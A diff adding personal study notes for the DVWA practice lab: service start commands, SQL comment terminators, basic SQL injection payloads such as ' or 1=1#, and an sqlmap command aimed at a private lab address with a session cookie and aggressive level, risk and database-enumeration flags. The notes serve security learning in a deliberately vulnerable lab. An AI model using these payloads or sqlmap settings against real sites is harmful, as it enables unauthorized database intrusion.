@@ -714,3 +714,33 @@ Burte force attack
 DDOS
 
 MITM
+
+========DVWA==========
+
+service apache2 start  = run server
+service mysql start  = run database from local machine
+
+Sustom commenting vectors 
+-- -
+--+-
+--/-
+
+-----Payloads-------
+' or 1=1#
+
+'1' or '1' = '1'
+'1' or '0' = '1'
+'0' or '1' = '1'
+
+
+sqlmap------------
+
+
+"http://192.168.88.133/DVWA/vulnerabilities/sqli/?id=&Submit=Submit#" --cookie="PHPSESSID=f4ed778d7426c2c16ef6cab4f08110a2; security=low"
+	
+
+
+replaced with = : ---> =
+		, ----> ;
+
+		--level=5 --risk=3 --dbs
